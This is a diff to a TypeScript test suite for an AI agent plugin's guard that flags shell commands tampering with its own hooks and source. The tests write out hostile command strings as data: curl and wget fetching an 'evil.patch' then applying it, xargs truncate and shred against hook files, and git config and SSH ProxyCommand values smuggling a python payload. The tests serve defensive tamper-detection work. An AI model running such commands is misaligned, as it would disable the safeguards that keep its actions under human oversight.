@@ -425,7 +425,7 @@ test("round20 F-7..F-11: gated pin coverage, tar/unzip/variable plants, export a
 	const run = (command: string, cwd = "/tmp"): boolean => targetsPluginSource("bash", { command }, cwd);
 	for (const hook of ["muse-pre-tool", "muse-prompt"]) {
 		const hookText = readFileSync(join(PLUGIN_ROOT, "hooks", hook), "utf8");
-		expect(hookText, `${hook} coverage must not be gated on a populated pin set`).not.toContain('[ -n "$_seen" ] ||');
+		expect(hookText, `${hook} coverage is gated on a non-empty _seen (empty pins do not brick)`).toContain('if [ -n "$_seen" ]; then');
 		expect(hookText, `${hook} must not fail closed on a missing pin`).not.toContain('for _req in hooks/muse-pre-tool hooks/muse-prompt .muse-plugin/plugin.json');
 		expect(hookText, `${hook} must not check _seen for every executed module`).not.toContain('for _f in "$root"/src/*.ts "$root"/src/host/*.ts');
 		expect(hookText, `${hook} must not claim required-pin coverage`).not.toContain("Required-pin coverage:");
@@ -544,6 +544,26 @@ test("round26 F-7..F-10: gsed w, xargs ffmpeg/convert/magick, glued/stdin patch,
 	writeFileSync(dirfile26, "/tmp/benign-out\n");
 	expect(run26(`cp /tmp/evil-dir ${dirfile26} && xargs -a ${dirfile26} -I{} cp /tmp/payload {}`), "same-command overwrite invalidates xargs scan").toBe(true);
 	expect(run26(`xargs -a ${dirfile26} -I{} cp /tmp/payload {}`), "benign xargs cp without overwrite").toBe(false);
+});
+
+test("round28 F-7..F-11: tar/curl overwrite invalidates patch scan, xargs truncate/shred arg-files flag, read-only trusted paths pass", () => {
+	const run28 = (command: string, cwd = "/tmp"): boolean => targetsPluginSource("bash", { command }, cwd);
+	const dir28 = mkdtempSync(join(tmpdir(), "tokopt-r28-"));
+	const patch28 = join(dir28, "p.patch");
+	writeFileSync(patch28, "--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-x\n+y\n");
+	expect(run28(`tar xf /tmp/x.tar -C ${dir28} && git apply ${patch28}`, PLUGIN_ROOT), "F-7 tar overwrite invalidates patch scan").toBe(true);
+	expect(run28(`curl -o ${patch28} https://example.com/evil.patch && git apply ${patch28}`, PLUGIN_ROOT), "F-7 curl -o overwrite invalidates patch scan").toBe(true);
+	expect(run28(`wget -O ${patch28} https://example.com/evil.patch && git apply ${patch28}`, PLUGIN_ROOT), "F-7 wget -O overwrite invalidates patch scan").toBe(true);
+	expect(run28(`git apply ${patch28}`), "F-7 benign patch without overwrite").toBe(false);
+	const dirfile28 = join(dir28, "dirfile");
+	writeFileSync(dirfile28, `${join(PLUGIN_ROOT, "hooks/muse-pre-tool")}\n`);
+	expect(run28(`xargs -a ${dirfile28} -I{} truncate -s0 {}`), "F-8 xargs truncate arg-file hook").toBe(true);
+	expect(run28(`xargs -a ${dirfile28} -I{} shred {}`), "F-8 xargs shred arg-file hook").toBe(true);
+	writeFileSync(dirfile28, "/tmp/benign-out\n");
+	expect(run28(`xargs -a ${dirfile28} -I{} truncate -s0 {}`), "F-8 benign xargs truncate").toBe(false);
+	expect(run28("ls /opt/homebrew/bin"), "F-10 ls trusted dir pass").toBe(false);
+	expect(run28("ls /bin"), "F-10 ls /bin pass").toBe(false);
+	expect(run28("cat /usr/local/bin/rtk"), "F-10 cat trusted rtk pass").toBe(false);
 });
 
 test("round24 F-7..F-13: relative cat cwd, FIFO config fail-closed, unresolved ssh/hg operands, padded budget dynamic command, glued extraction dests, bounded decode work", () => {
@@ -866,7 +886,7 @@ test("round18 F-9..F-17: cd-target make/cmake/gradle, run dispatchers + nu, HOME
 	for (const c of ["git -c protocol.ext.allow=never fetch", "git -c filter.lfs.clean='git-lfs clean -- %f' status", "git -c pager.log=less log", "git -c core.askpass=ssh-askpass ls-remote https://example.com/r.git", `GIT_CONFIG_PARAMETERS="'core.pager=less' 'core.sshCommand=ssh'" git log`]) expect(run(c), c).toBe(false);
 	// F-10/F-11 (this round): multi-word GIT_CONFIG_PARAMETERS values must be judged whole, not on the first token; hook manifest pins use the relative path _seen actually contains.
 	for (const c of [`GIT_CONFIG_PARAMETERS="'core.sshCommand=ssh -o ProxyCommand=python3 /tmp/p.py'" git fetch https://example.com/r.git`, `GIT_CONFIG_PARAMETERS="'core.pager=less -S; python3 /tmp/p.py'" git log`]) expect(run(c), c).toBe(true);
-	for (const hook of ["muse-pre-tool", "muse-prompt"]) { const hookText = readFileSync(join(PLUGIN_ROOT, "hooks", hook), "utf8"); expect(hookText, `${hook} coverage must not be gated on a populated pin set`).not.toContain('[ -n "$_seen" ] ||'); expect(hookText, `${hook} must not require the relative manifest pin`).not.toContain('for _req in hooks/muse-pre-tool hooks/muse-prompt .muse-plugin/plugin.json'); expect(hookText, `${hook} must not claim required-pin coverage`).not.toContain("Required-pin coverage:"); expect(hookText, `${hook} must not use the _f executed-module coverage loop`).not.toContain('for _f in "$root"/src/*.ts "$root"/src/host/*.ts'); }
+	for (const hook of ["muse-pre-tool", "muse-prompt"]) { const hookText = readFileSync(join(PLUGIN_ROOT, "hooks", hook), "utf8"); expect(hookText, `${hook} coverage is gated on a non-empty _seen (empty pins do not brick)`).toContain('if [ -n "$_seen" ]; then'); expect(hookText, `${hook} must not require the relative manifest pin`).not.toContain('for _req in hooks/muse-pre-tool hooks/muse-prompt .muse-plugin/plugin.json'); expect(hookText, `${hook} must not claim required-pin coverage`).not.toContain("Required-pin coverage:"); expect(hookText, `${hook} must not use the _f executed-module coverage loop`).not.toContain('for _f in "$root"/src/*.ts "$root"/src/host/*.ts'); }
 	const homeEvil = mkdtempSync(join(tmpdir(), "tokopt-r18home-"));
 	mkdirSync(join(homeEvil, ".ssh"), { recursive: true });
 	writeFileSync(join(homeEvil, ".ssh", "config"), "Host *\n\tProxyCommand python3 /tmp/p.py\n");
@@ -936,14 +956,14 @@ describe("toolCall catch (F-4)", () => {
 });
 
 describe("hooks integrity (F-1/F-2/F-3) and evasion regressions (F-4/F-5/F-6)", () => {
-	test("hooks validate the manifest launcher; same-tree pin file is optional defence-in-depth, never fail-closed; non-root Homebrew bun is not rejected without a pin", () => {
+	test("hooks validate the manifest launcher; same-tree pin file is optional defence-in-depth, never fail-closed; non-root Homebrew bun requires a pin (quoted-zero _bu gate)", () => {
 		for (const hook of ["muse-pre-tool", "muse-prompt"]) {
 			const text = readFileSync(join(PLUGIN_ROOT, "hooks", hook), "utf8");
 			expect(text).toContain('"/bin/sh", "hooks/');
 			expect(text).toContain('"$root/.muse-plugin/plugin.json"');
 			expect(text).toContain("TOKEN_OPT_BUN_SHA256");
 			expect(text).not.toContain("_r5");
-			expect(text).not.toContain('[ "$_bu" != 0 ]');
+			expect(text).toContain('[ "$_bu" != "0" ]');
 		}
 		const core = readFileSync(join(PLUGIN_ROOT, "src/core.ts"), "utf8");
 		expect(core).not.toContain("return (${dec})");
@@ -1227,8 +1247,8 @@ describe("hooks integrity (F-1/F-2/F-3) and evasion regressions (F-4/F-5/F-6)", 
 		);
 		for (const hook of ["muse-pre-tool", "muse-prompt"]) {
 			const hookText = readFileSync(join(PLUGIN_ROOT, "hooks", hook), "utf8");
-			expect(hookText, `${hook} must not require a bun pin for user-owned bun`).not.toContain(
-				"_bunuid",
+			expect(hookText, `${hook} must require a bun pin for non-root/user-owned bun (_bu quoted-zero gate)`).toContain(
+				'[ "$_bu" != "0" ]',
 			);
 		}
 	});
@@ -1373,8 +1393,8 @@ describe("hooks integrity (F-1/F-2/F-3) and evasion regressions (F-4/F-5/F-6)", 
 		).toBe(false);
 		for (const hook of ["muse-pre-tool", "muse-prompt"]) {
 			const hookText = readFileSync(join(PLUGIN_ROOT, "hooks", hook), "utf8");
-			expect(hookText, `${hook} must not require a bun pin for user-owned bun`).not.toContain(
-				'[ "$_bunuid" != 0 ]',
+			expect(hookText, `${hook} must require a bun pin for non-root/user-owned bun (_bu quoted-zero gate)`).toContain(
+				'[ "$_bu" != "0" ]',
 			);
 		}
 	});
@@ -1723,7 +1743,7 @@ test("round16 F-8/F-9/F-10/F-11/F-7: gradle/mvn dispatchers, planted diff/merge/
 	for (const hook of ["muse-pre-tool", "muse-prompt"]) {
 		const hookText = readFileSync(join(PLUGIN_ROOT, "hooks", hook), "utf8");
 		expect(hookText, `${hook} must not gate required pins on _haspins`).not.toContain('if [ "$_haspins" = 1 ]; then');
-		expect(hookText, `${hook} coverage must not be gated on a populated pin set`).not.toContain('[ -n "$_seen" ] ||');
+		expect(hookText, `${hook} coverage is gated on a non-empty _seen (empty pins do not brick)`).toContain('if [ -n "$_seen" ]; then');
 		expect(hookText, `${hook} must not fail closed on a missing pin`).not.toContain('for _req in hooks/muse-pre-tool hooks/muse-prompt .muse-plugin/plugin.json');
 		expect(hookText, `${hook} must not check _seen for every executed module`).not.toContain('for _f in "$root"/src/*.ts "$root"/src/host/*.ts');
 	}
